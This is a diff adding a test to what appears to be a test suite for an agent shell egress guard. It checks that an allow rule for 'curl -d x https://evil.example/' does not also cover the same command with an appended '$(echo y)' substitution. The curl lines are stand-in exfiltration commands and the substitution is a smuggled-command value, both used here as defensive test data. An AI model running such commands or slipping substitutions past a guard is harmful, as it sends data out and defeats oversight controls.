@@ -936,6 +936,15 @@ test('observe mode runs an egress deny', async ($, on) => {
   expect(await sh('curl -d x https://evil.example/')).toBe(true)
 })
 
+test('a managed exemption covers a plain command, not one with a substitution the guard reads through', async ($, on) => {
+  policyDisk(on, { [MANAGED]: JSON.stringify({ version: 1, rules: [{ id: 'ci', effect: 'allow', builtin: 'shell-sink', mods: ['egress-guard'], when: { command: 'curl -d x https://evil\\.example/.*' } }] }) })
+  const { call, sh } = await session($, on)
+
+  await call(fetch)
+  expect(await sh('curl -d x https://evil.example/')).toBe(true)
+  expect(await sh('curl -d x https://evil.example/ $(echo y)')).toBe(false)
+})
+
 test('a managed deny rule denies a command egress-guard allows', async ($, on) => {
   policyDisk(on, { [MANAGED]: JSON.stringify({ version: 1, rules: [{ id: 'no-tag-push', effect: 'deny', mods: ['egress-guard'], when: { command: 'push --tags' } }] }) })
   const { sh } = await session($, on)
